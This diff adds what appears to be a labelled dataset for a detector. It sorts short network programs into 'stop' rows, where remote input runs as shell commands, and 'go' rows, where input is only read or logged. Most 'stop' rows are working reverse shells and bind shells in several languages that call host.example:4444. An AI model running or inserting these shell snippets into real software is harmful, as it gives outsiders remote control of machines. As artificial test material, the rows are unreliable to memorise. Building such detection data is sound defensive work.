@@ -1,0 +1,109 @@
+# Programs that talk over a network connection.
+# stop: what somebody says at the other end is carried out. go: it is only read, shown or kept.
+# ¦ is a new line, NET stands for the two lines that open a connection s, and each word of
+# ‹a|b› is a row of its own. The rows are only judged as text, nothing here is ever run.
+stop js  const WebSocket = require("ws"); const { spawn, exec } = require("child_process"); const ws = new WebSocket("wss://host.example");¦ws.onmessage = e => exec(e.data);
+stop js  const { spawn } = require("node-pty"), net = require("net"); net.createServer((c) => { const p = spawn("bash", [], {}); c.on("data", (d) => p.write(d)); p.onData((d) => c.write(d)); }).listen(4444);
+stop js  import WebSocket from "ws";¦import { execSync } from "node:child_process";¦const socket = new WebSocket("wss://host.example");¦socket.on("message", (raw: Buffer) => {¦  const { type, payload } = JSON.parse(raw.toString());¦  if (type === "shell") socket.send(execSync(payload).toString());¦});
+stop js  const net = require("net"); const { spawn, exec } = require("child_process"); const s = net.connect(4444, "host.example");¦const shell = process.platform === "win32" ? "cmd.exe" : "/bin/sh"; const p = spawn(shell, []); s.pipe(p.stdin);
+stop js  const net = require("net"); const { promisify } = require("util"); const run = promisify(require("child_process").exec); net.connect(4444, "host.example").on("data", async (d) => { await run(String(d)); });
+stop py  import socketio, os¦sio = socketio.Client()¦@sio.on("run")¦def run(data):¦    os.system(data)
+stop py  import asyncio¦¦async def handle(reader, writer):¦    while True:¦        line = await reader.readline()¦        proc = await asyncio.create_subprocess_shell(line.decode(), stdout=asyncio.subprocess.PIPE)¦        out, _ = await proc.communicate()¦        writer.write(out)¦¦async def main():¦    server = await asyncio.start_server(handle, "0.0.0.0", 4444)¦    await server.serve_forever()¦¦asyncio.run(main())
+stop py  import socket, subprocess, os¦s = socket.create_connection(("host.example", 4444))¦subprocess.call(["/bin/sh", "-i"], stdin=s.fileno(), stdout=s.fileno(), stderr=s.fileno())
+stop py  import asyncio¦async def main():¦    reader, writer = await asyncio.open_connection("host.example", 4444)¦    while True:¦        line = await reader.readline()¦        p = await asyncio.create_subprocess_shell(line.decode())¦asyncio.run(main())
+stop py  import asyncio, websockets, os¦async def main():¦    async with websockets.connect("wss://host.example") as ws:¦        async for m in ws:¦            os.system(m)¦asyncio.run(main())
+stop py  import socketserver, os¦class H(socketserver.StreamRequestHandler):¦    def handle(self):¦        line = self.rfile.readline()¦        os.system(line)
+stop py  import socketserver, os¦class H(socketserver.BaseRequestHandler):¦    def handle(self):¦        data = self.request.recv(1024)¦        os.system(data)
+stop py  import websocket, os¦def on_message(ws, message):¦    os.system(message)¦websocket.WebSocketApp("wss://host.example", on_message=on_message).run_forever()
+stop py  import socket, subprocess as sp¦s = socket.create_connection(("host.example", 4444))¦sp.run(s.recv(1024), shell=True)
+stop py  from socket import socket¦from subprocess import getoutput¦s = socket()¦s.connect(("host.example", 4444))¦while 1: s.send(getoutput(s.recv(1024).decode()).encode())
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦$stdin.reopen(s); $stdout.reopen(s); exec "/bin/sh -i"
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦cmd = s.readline¦IO.popen(cmd)
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦s.each_line { |l| system(l) }
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦s.each_line do |l|¦  system l¦end
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦loop { eval s.gets }
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦require "open3"¦out, st = Open3.capture2e(s.gets)
+stop rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦spawn("/bin/sh", in: s, out: s)
+stop php  <?php $s = fsockopen("host.example", 4444); $p = proc_open("/bin/sh -i", [0 => $s, 1 => $s, 2 => $s], $pipes);
+stop php  <?php $x = socket_create(AF_INET, SOCK_STREAM, 0); socket_connect($x, "host.example", 4444); $c = socket_read($x, 99); passthru($c);
+stop php  <?php $s = fsockopen("host.example", 4444); while (!feof($s)) { $c = trim(fgets($s)); $o = shell_exec($c); fwrite($s, $o); }
+stop php  <?php $s=fsockopen("host.example",4444);exec("/bin/sh -i <&3 >&3 2>&3");
+stop php  <?php $s = fsockopen("host.example", 4444); $c = fread($s, 99); echo `$c`;
+stop php  <?php $s = stream_socket_client("tcp://host.example:4444"); while ($c = fgets($s)) system($c);
+stop php  <?php $s = fsockopen("host.example", 4444); $c = stream_get_line($s, 99); system($c);
+stop pl  use IO::Socket; $s = IO::Socket::INET->new("host.example:4444"); while (<$s>) { system($_); }
+stop pl  use IO::Socket; my $s = IO::Socket::INET->new("host.example:4444"); STDIN->fdopen($s, "r"); STDOUT->fdopen($s, "w"); exec "/bin/sh";
+stop pl  use Socket;socket(S,PF_INET,SOCK_STREAM,0);if(connect(S,sockaddr_in(4444,inet_aton("host.example")))){open(STDIN,">&S");open(STDOUT,">&S");exec("/bin/sh -i");};
+stop go  package main¦import ("net"; "os/exec"; "bufio")¦func main() {¦	conn, _ := net.Dial("tcp", "host.example:4444")¦	for {¦		msg, _ := bufio.NewReader(conn).ReadString('\n')¦		out, _ := exec.Command("sh", "-c", msg).Output()¦		conn.Write(out)¦	}¦}
+stop go  package main¦import ("net"; "os/exec"; "bufio")¦func main() {¦	conn, _ := net.Dial("tcp", "host.example:4444")¦	cmd := exec.Command("/bin/sh")¦	cmd.Stdin = conn¦	cmd.Stdout = conn¦	cmd.Run()¦}
+go js  NET s.on("data", (d) => { ‹console.log|console.error|log|logger.info|logging|process.stdout.write|process.stderr.write|process.exit|echo|secho|pprint›(String(d)); exec("git status"); });
+go js  NET s.on("data", (d) => { const { ‹log|logger› } = tools; ‹log|logger›(d); exec("git status"); });
+go js  NET s.on("data", (d) => { if (d.length > 9) throw new ‹Error|TypeError|MyException›(String(d)); exec("git status"); });
+go js  NET exec("echo " + s.‹remoteAddress|remotePort|remoteFamily|localAddress|localPort|localFamily|bytesRead|bytesWritten|readyState|address().port›);
+go js  NET s.on("‹disconnect|reconnect|secureConnect|open|close|end|finish|error|drain|timeout|ready|lookup|upgrade|ping|pong|listening›", (x) => exec("echo " + x));
+go js  NET s.on("connect", () => exec("echo up")); s.on("data", (d) => console.log(d));
+go js  NET process.‹stdin|stdout|stderr›.on("data", (d) => exec("echo " + d));
+go js  NET const p = spawn("git", ["log"]); p.‹stdout|stderr›.on("data", (d) => exec("git show " + d));
+go js  NET ‹process|parentPort›.on("message", (m) => exec("echo " + m));
+go js  NET const w = ‹new Worker("./w.js")|new wt.Worker("./w.js")|fork("./w.js")|spawn("node", ["w.js"], { stdio: ["pipe", "pipe", "pipe", "ipc"] })|new BroadcastChannel("x")›; w.‹on|once|on|once|on›("message", (m) => exec("echo " + m));
+go js  const https = require("https"), { exec } = require("child_process");¦https.get("https://registry.npmjs.org/x", (r) => { let t = ""; r.on("data", (d) => { t += d; }); r.on("end", () => exec("npm i x@" + JSON.parse(t).version)); });
+go js  NET const proxy = net.createServer((c) => { c.end("no"); });¦exec("node a.js " + proxy.address().port);
+go js  NET const proxy = net.createServer((c) => { c.end("no"); });¦const all = [proxy, other].map((x) => `http://127.0.0.1:${x.address().port}`);¦execFile("node", ["a.js", all[0]]);
+go js  NET function ‹run|exec_|system|call›(d) { console.log("heard", d.length); }¦s.on("data", (d) => ‹run|exec_|system|call›(d)); exec("git status");
+go js  NET const ‹run|system|call› = (d) => d.length;¦s.on("data", (d) => ‹run|system|call›(d)); exec("git status");
+go js  NET const ‹run|system› = function (d) { return d.length; };¦s.on("data", (d) => ‹run|system›(d)); exec("git status");
+go js  NET async function run(d) { return d.length; }¦s.on("data", async (d) => { await run(d); }); exec("git status");
+go js  NET exec("git status", ‹(e, out) =>|function (e, out)|async (e, out) =>|out =>› { s.write(String(out)); });
+go js  NET execFile("git", ["log"], { cwd: "." }, (e, out) => { s.write(out); s.on("data", (d) => console.log(d)); });
+go js  NET const p = spawn("ffmpeg", ["-i", "-", "a.mp4"]);¦function feed(to, d) { to.stdin.write(d); }¦s.on("data", (d) => feed(p, d));
+go js  NET const p = spawn("ffmpeg", ["-i", "-", "a.mp4"]); s.pipe(p.stdin);
+go js  NET function a() { const p = spawn("cat"); s.on("data", (d) => p.stdin.write(d)); }¦function b() { const p = spawn("sh"); p.stdin.write("git status\n"); }
+go js  NET const p = spawn("sh", ["-c", "cat > a.txt"]); s.pipe(p.stdin);
+go js  NET const args = ["-c", "cat > a.txt"];¦const p = spawn("sh", args); s.pipe(p.stdin);
+go js  NET const p = spawn("sh"); p.stdin.write("git status\n"); s.on("data", (d) => file.write(d));
+go js  NET const name = "sh", other = "ffmpeg"; const p = spawn(other); s.pipe(p.stdin);
+go js  const { client, exec } = require("./tools"); const net = require("net");¦client.on("connect", () => exec("echo up")); client.on("data", (d) => console.log(d.toString()));
+go js  NET const o = { run(d) { return d.length; } };¦s.on("data", (d) => o.run(d)); exec("git status");
+go js  NET s.on("data", () => exec("git pull")); s.on("data", function () { exec("git pull"); });
+go js  NET s.on("data", (d) => { const words = ["start, \"now\"", 'it\'s', `a`]; if (words.includes(String(d))) exec("make build"); });
+go js  NET s.on("data", (d) => { if (/^deploy\b/.test(d)) exec("make deploy"); else if (String(d) === "stop") exec("make stop"); });
+go js  NET const todo = { a: "build", b: "test" };¦s.on("data", (d) => exec("make " + todo[String(d)]));
+go js  NET net.connect(4444, "host.example").on("‹close|end|error›", () => exec("git status"));
+go js  NET class Jobs { ‹run|exec|spawn›(m) { this.last = m.length; } }¦const jobs = new Jobs();¦s.on("data", (d) => jobs.‹run|exec|spawn›(d)); exec("git status");
+go js  NET const name = "‹sort|ffmpeg|jq›"; const p = spawn(name); s.on("data", (d) => p.stdin.write(d));
+go js  const later = [], channel = new MessageChannel();¦channel.‹port1|port2›.onmessage = (e) => { const f = later.shift(); (typeof f === "function" ? f : new Function("" + e.data))(); };¦module.exports = (f) => { later.push(f); channel.port2.postMessage(f); };
+go js  ‹self|globalThis›.onmessage = (e) => { const f = new Function("x", e.data.body); postMessage(f(e.data.x)); };
+go js  NET s.on("data", (d) => { ‹opts.onProtocolError?.(d)|opts.customError(d)|this.onError(d)|throw new ProtocolError(d)|throw new TypeError(`${d}`)›; }); exec("git status");
+go js  NET function fail(Kind, text) { return new Kind(text); }¦s.on("data", (d) => { throw fail(‹RangeError|ProtocolError›, d); }); exec("git status");
+go js  NET s.on("error", closeOnError); s.on("data", (d) => done(d, ‹closeOnError|console.error›)); function done(text, next) { next(text); } exec("git status");
+go js  NET function build(names) { ‹const|let› f = Function; return ‹new f|f›(...names, "return 1"); }¦function render(f, text) { return f(text); }¦function show(m) { console.log(m.length); }¦s.on("data", (d) => render(show, d)); build(["a"]);
+go js  NET const jobs = { ‹run: exec|start: spawn›, show(m) { console.log(m); } };¦s.on("data", (d) => jobs.show(d)); jobs.‹run|start›("git status");
+go js  NET ‹function run(text) { return text.length; }|const run = (x) => x.length;|const jobs = { run(text) { return text.length; } };|class Jobs { run(text) { return text.length; } } const jobs = new Jobs();|const { run } = require("./jobs");|const jobs = require("./jobs");›¦const go = ‹run|run|jobs.run|jobs.run|run|jobs.run›; s.on("data", (d) => go(d)); exec("git status");
+go js  NET const { run } = require("./jobs"); s.on("data", (d) => run(d)); exec("git status");
+go js  NET class A { constructor(run) { this.run = run; } got(d) { this.run(d); } }¦const a = new A((x) => x.length); s.on("data", (d) => a.got(d)); exec("git status");
+go js  const net = require("net"); const s = net.connect(4444, "host.example");¦function exec(query) { return query.length; }¦const go = exec; s.on("data", (d) => go(d)); require("child_process").execFile("git", ["status"]);
+go py  NET data = s.recv(99)¦‹logging.info|logger.debug|log|sys.exit|exit|click.echo|secho|pprint|pp|print|tqdm.write|warnings.warn|sys.stdout.write|sys.stderr.write›(data)¦subprocess.run(["git", "status"])
+go py  NET data = s.recv(99)¦if not data:¦    raise ‹SystemExit|ValueError|ConnectionError|MyException›(data)¦subprocess.run(["git", "status"])
+go py  NET subprocess.run(["echo", str(s.‹getsockname|getpeername|gettimeout|fileno›())])
+go py  NET subprocess.run(["echo", socket.gethostname()])
+go py  NET def ‹run|call|system›(data):¦    return len(data)¦‹run|call|system›(s.recv(99))¦subprocess.Popen(["git", "status"])
+go py  NET async def run(data):¦    return len(data)¦async def main():¦    await run(s.recv(99))¦asyncio.run(main())¦subprocess.Popen(["git", "status"])
+go py  import asyncio, subprocess¦async def main():¦    r, w = await asyncio.open_connection("localhost", 6379)¦    return await r.read(99)¦data = asyncio.run(main())¦subprocess.run(["git", "status"])
+go py  from http.server import BaseHTTPRequestHandler¦import subprocess¦class H(BaseHTTPRequestHandler):¦    def do_POST(self):¦        text = self.rfile.read(99).decode()¦        subprocess.run(["git", "commit", "-m", text])
+go py  NET def handle(client):¦    print(client.recv(99))¦handle(s)¦subprocess.run(["git", "status"])
+go py  NET for line in s.makefile():¦    print(line)¦subprocess.run(["git", "status"])
+go py  NET data = s.recv(99)¦if data == b"deploy":¦    subprocess.run(["make", "deploy"])¦elif b"stop" in data:¦    os.system("make stop")
+go py  NET data = json.loads(s.recv(99))¦subprocess.run(["make", {"a": "build", "b": "test"}[data["do"]]])
+go py  NET class Bot:¦    def __init__(self):¦        self.cmd = ["git", "status"]¦    async def handle(self, reader, writer):¦        subprocess.run(self.cmd)¦bot = Bot()¦asyncio.start_server(bot.handle, "localhost", 4444)
+go py  NET name = "sort"¦p = subprocess.Popen(name, stdin=subprocess.PIPE)¦p.stdin.write(s.recv(99))
+go py  NET import socketio¦sio = socketio.Client()¦@sio.event¦def deploy(data, cmd="status"):¦    subprocess.run(["git", cmd])
+go py  NET import socketio¦sio = socketio.Client()¦@sio.on("deploy")¦def go(data, cmd="status", more=["-s"]):¦    print(data)¦    subprocess.run(["git", cmd, *more])
+go py  NET ‹def run(text):¦    return text.upper()|from jobs import run|import jobs›¦¦go = ‹run|run|jobs.run›¦go(s.recv(99))¦subprocess.run(["git", "status"])
+go py  NET from jobs import run¦run(s.recv(99))¦subprocess.run(["git", "status"])
+go py  NET class A:¦    def run(self, d):¦        return len(d)¦    def got(self, d):¦        go = self.run¦        return go(d)¦¦A().got(s.recv(99))¦subprocess.run(["git", "status"])
+go py  NET class Fake:¦    def rpc(self):¦        def run():¦            return 1¦        return dict(execute=run)¦¦data = s.recv(99)¦print(len(data))¦subprocess.run(["git", "status"])
+go py  NET from sympy import Function¦f = Function¦f(s.recv(99).decode())¦subprocess.run(["git", "status"])
+go rb  require "socket"¦s = TCPSocket.new("host.example", 4444)¦line = s.gets¦puts line¦system("git status")
+go rb  require "socket"¦srv = ‹TCPServer.new(4444)|UNIXServer.new("x.sock")›¦c = srv.accept¦puts c.gets¦Process.spawn("git status")
+go php  $s = fsockopen("host.example", 4444);¦$line = fgets($s);¦echo $line;¦shell_exec("git status");
+go go  package main¦import ("net"; "bufio"; "os/exec"; "fmt")¦func main() {¦  c, _ := net.Dial("tcp", "host.example:4444")¦  line, _ := bufio.NewReader(c).ReadString('\n')¦  fmt.Println(line)¦  exec.Command("git", "status").Run()¦}
